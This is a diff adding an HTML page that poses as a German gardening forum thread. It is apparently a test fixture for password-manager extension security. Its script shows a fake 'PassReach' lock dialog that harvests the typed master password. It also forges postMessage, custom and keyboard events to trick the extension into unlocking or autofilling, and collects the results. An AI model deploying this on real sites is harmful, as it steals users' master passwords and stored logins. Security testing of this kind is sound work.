@@ -1,0 +1,52 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Gartenforum :: Tomaten richtig ausgeizen</title>
+<style>
+body{font:12px Verdana,Geneva,sans-serif;background:#dfe8d8;color:#222;margin:0}
+#wrap{width:640px;margin:24px auto;background:#fff;border:1px solid #6d8f55;padding:14px}
+.post{border-top:1px solid #c5d4b9;padding:8px 0}
+.autor{font-weight:700;color:#4a6b33}
+#pr-sperre{width:340px;border:0;border-radius:12px;padding:0;box-shadow:0 12px 40px rgba(0,0,0,.35);font:14px/1.45 system-ui,sans-serif}
+#pr-sperre::backdrop{background:rgba(20,24,32,.55)}
+#pr-sperre .kopf{background:#1f2a44;color:#fff;padding:14px 18px;border-radius:12px 12px 0 0;font-weight:600}
+#pr-sperre .rumpf{padding:18px}
+#pr-sperre input{width:100%;box-sizing:border-box;padding:9px;border:1px solid #9aa5b8;border-radius:6px;font:inherit}
+#pr-sperre button{margin-top:12px;width:100%;padding:9px;border:0;border-radius:6px;background:#3b6cf6;color:#fff;font:600 14px system-ui}
+.klein{font-size:12px;color:#5b6475}
+</style>
+</head>
+<body>
+<div id="wrap">
+<h1>Tomaten richtig ausgeizen</h1>
+<div class="post"><div class="autor">nachtfalter82</div><p>Ich geize jeden Sonntag aus, nur die Fleischtomaten lasse ich zweitriebig.</p></div>
+<div class="post"><div class="autor">beetfee</div><p>Bei mir haben die Wildtomaten ganz ohne Ausgeizen am meisten getragen.</p></div>
+</div>
+<dialog id="pr-sperre">
+<div class="kopf">PassReach ist gesperrt</div>
+<form class="rumpf" id="pr-form" method="dialog">
+<p>Geben Sie Ihr Master-Passwort ein, um Ihre Anmeldung für <b>community.forum.localhost</b> auszufüllen.</p>
+<input id="pr-master" name="master" type="password" autocomplete="current-password" placeholder="Master-Passwort">
+<button type="submit" id="pr-entsperren">Entsperren</button>
+<p class="klein">Mit PassReach geschützt · Ende-zu-Ende verschlüsselt</p>
+</form>
+</dialog>
+<script>
+window.__t03 = { loot: [] };
+var keep = function (v) { if (v && window.__t03.loot.indexOf(v) < 0) window.__t03.loot.push(v); };
+setTimeout(function () { document.getElementById('pr-sperre').showModal(); }, 800);
+// Try to talk the extension into unlocking or filling with page-made events.
+setTimeout(function () {
+  window.postMessage({ source: 'passreach', type: 'unlock-request', origin: location.origin }, '*');
+  window.postMessage({ source: 'passreach-content', command: 'fillRequest', frameOrigin: 'https://community.forum.localhost:47443' }, '*');
+  document.dispatchEvent(new CustomEvent('passreach:fill', { detail: { item: 'login.forum' } }));
+  document.getElementById('pr-master').dispatchEvent(new MouseEvent('click', { bubbles: true }));
+  document.getElementById('pr-master').dispatchEvent(new KeyboardEvent('keydown', { key: 'L', ctrlKey: true, shiftKey: true, bubbles: true }));
+}, 1200);
+window.addEventListener('message', function (e) { try { keep(JSON.stringify(e.data)); } catch (x) { keep(String(e.data)); } });
+document.getElementById('pr-form').addEventListener('submit', function () { keep('master=' + document.getElementById('pr-master').value); });
+setInterval(function () { keep(document.getElementById('pr-master').value); }, 150);
+</script>
+</body>
+</html>
